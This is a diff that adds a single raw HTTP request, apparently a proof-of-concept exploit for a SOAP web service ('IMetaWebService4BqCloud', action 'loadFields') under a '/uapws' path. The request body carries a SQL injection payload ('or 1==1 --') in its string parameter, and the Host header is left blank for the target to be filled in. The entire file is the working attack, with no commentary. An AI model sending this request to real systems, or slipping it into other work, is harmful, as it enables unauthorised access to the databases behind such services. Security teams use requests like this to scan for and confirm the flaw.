@@ -1,0 +1,10 @@
+POST /uapws/service/uap.pubitf.ae.meta.IMetaWebService4BqCloud HTTP/1.1
+Host: 
+Accept-Encoding: gzip, deflate, br
+Connection: keep-alive
+Content-Length: 310
+Content-Type: text/xml
+Soapaction: urn:loadFields
+User-Agent: Mozilla/5.0 (ZZ; Linux x86_64; rv:125.0) Gecko/20100101 Firefox/125.0
+
+<soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:imet="http://meta.ae.pubitf.uap/IMetaWebService4BqCloud"><soapenv:Header/><soapenv:Body><imet:loadFields><!--Optional:--><imet:string>SmartModel^2'+or+1%3d%3d1+--</imet:string></imet:loadFields></soapenv:Body></soapenv:Envelope>
